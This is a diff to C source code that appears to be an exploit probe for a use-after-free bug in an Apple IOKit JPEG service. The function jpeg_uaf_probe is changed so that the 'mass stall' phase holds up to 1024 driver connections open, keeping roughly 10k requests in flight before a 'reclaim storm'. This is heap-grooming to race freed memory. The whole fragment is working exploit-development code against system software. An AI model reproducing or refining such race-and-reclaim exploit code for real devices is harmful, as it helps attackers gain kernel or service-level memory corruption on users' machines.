@@ -1545,8 +1545,11 @@ typedef struct __attribute__((packed)) {
 
 static volatile int g_jpeg_stop = 0;
 #define JPEG_MAX_RECLAIM 32
+#define JPEG_MAX_STALL 1024
 static io_connect_t g_jpeg_reclaim[JPEG_MAX_RECLAIM];
 static volatile int g_jpeg_reclaim_count = 0;
+static io_connect_t g_jpeg_stall[JPEG_MAX_STALL];
+static volatile int g_jpeg_stall_count = 0;
 
 static io_service_t jpeg_find_service(void)
 {
@@ -1686,10 +1689,12 @@ static void jpeg_uaf_probe(void)
     IOServiceClose(probe0);
     usleep(300000);
 
-    // mass stall: 8x100 conns x 10 reqs = ~8000 in-flight, codec spread 0-3
-    const int STHREADS = 8, SITERS = 100, SREQS = 10;
+    // mass stall: keep conns OPEN so requests stay queued in codec vectors.
+    // hidra kept ~9k conns open; we cap at 1024 x 10 reqs ~= 10k in flight.
+    const int STHREADS = 8, SITERS = 128, SREQS = 10;
     __block int32_t sConn = 0, sReq = 0, sFail = 0;
-    printf("[i] 20687: mass stall start %dx%dx%d\n", STHREADS, SITERS, SREQS);
+    printf("[i] 20687: mass stall start %dx%dx%d (conns kept open)\n",
+           STHREADS, SITERS, SREQS);
     dispatch_group_t sgroup = dispatch_group_create();
     for (int t = 0; t < STHREADS; t++) {
         dispatch_group_async(sgroup, dispatch_get_global_queue(QOS_CLASS_USER_INITIATED, 0), ^{
@@ -1701,14 +1706,17 @@ static void jpeg_uaf_probe(void)
                 int cnt = jpeg_submit(mc, srcID, dstID, W, H, SREQS,
                                       0x31310000 + (t << 8) + i, 0, (i + t) & 3);
                 if (cnt < SREQS) __sync_fetch_and_add(&sFail, 1);
-                IOServiceClose(mc);
+                int idx = __sync_fetch_and_add(&g_jpeg_stall_count, 1);
+                if (idx < JPEG_MAX_STALL) g_jpeg_stall[idx] = mc;
+                else IOServiceClose(mc);
                 __sync_fetch_and_add(&sReq, cnt);
                 __sync_fetch_and_add(&sConn, 1);
             }
         });
     }
     dispatch_group_wait(sgroup, dispatch_time(DISPATCH_TIME_NOW, 180 * NSEC_PER_SEC));
-    printf("[i] 20687: mass stall done conn=%d req=%d fail=%d\n", sConn, sReq, sFail);
+    printf("[i] 20687: mass stall done conn=%d req=%d fail=%d held=%d\n",
+           sConn, sReq, sFail, g_jpeg_stall_count);
     usleep(1000000);
 
     // early reclaim storm (stays in flight)
@@ -1864,6 +1872,9 @@ static void jpeg_uaf_probe(void)
     g_jpeg_stop = 1;
     for (int i = 0; i < g_jpeg_reclaim_count && i < JPEG_MAX_RECLAIM; i++) {
         if (g_jpeg_reclaim[i]) { IOServiceClose(g_jpeg_reclaim[i]); g_jpeg_reclaim[i] = 0; }
+    }
+    for (int i = 0; i < g_jpeg_stall_count && i < JPEG_MAX_STALL; i++) {
+        if (g_jpeg_stall[i]) { IOServiceClose(g_jpeg_stall[i]); g_jpeg_stall[i] = 0; }
     }
     CFRelease(src); CFRelease(dst); IOObjectRelease(svc);
     printf("[i] 20687: UAF probe done\n");
